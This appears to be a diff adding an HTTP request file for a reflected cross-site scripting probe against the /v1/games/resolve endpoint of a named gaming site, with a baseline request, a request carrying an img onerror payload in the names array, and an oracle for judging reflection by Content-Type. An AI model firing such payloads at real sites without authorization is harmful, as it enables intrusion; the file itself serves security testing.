@@ -1,0 +1,28 @@
+# rxss-03 — POST /v1/games/resolve names[] free-string reflection + content-type oracle
+# NET-NEW: names[] was fired FUNCTIONALLY ({names:["portal"]}->200) but NEVER injection-fired
+# (clutch-binroutes 2026-12-15 Escalation B). The /games/search `q` refutation does NOT transfer:
+# that refutation tested quote-break/LIKE on a TOKENIZED SEARCH INDEX and "q not reflected" on a
+# DIFFERENT handler; resolve is a batch-resolver with a distinct response shape never checked for echo.
+# Unauth, credentials:'omit', same-origin fetch from /invite. One shot, >=2.5s, stop-on-429.
+
+# baseline
+POST /v1/games/resolve HTTP/1.1
+Host: clutch.instant-gaming.com
+Content-Type: application/json
+
+{"names":["portal"]}
+
+###
+
+# confirm (single changed variable: one array element carries the breakout marker)
+POST /v1/games/resolve HTTP/1.1
+Host: clutch.instant-gaming.com
+Content-Type: application/json
+
+{"names":["ig-rxss-RES-7391<img src=x onerror=console.log('ig-rxss-RES-7391')>"]}
+
+# ORACLE: read response body + Content-Type.
+#   CONFIRM = marker reflected UNENCODED in the body AND Content-Type is text/html (or no CT + sniffable).
+#   REFUTE  = Content-Type: application/json (expected — no HTML execution context), or marker absent,
+#             or JSON-escaped, or 422/not-found with no value echo.
+# Even a verbatim JSON echo is REFUTED for this class unless CT renders as HTML. STOP on first result.
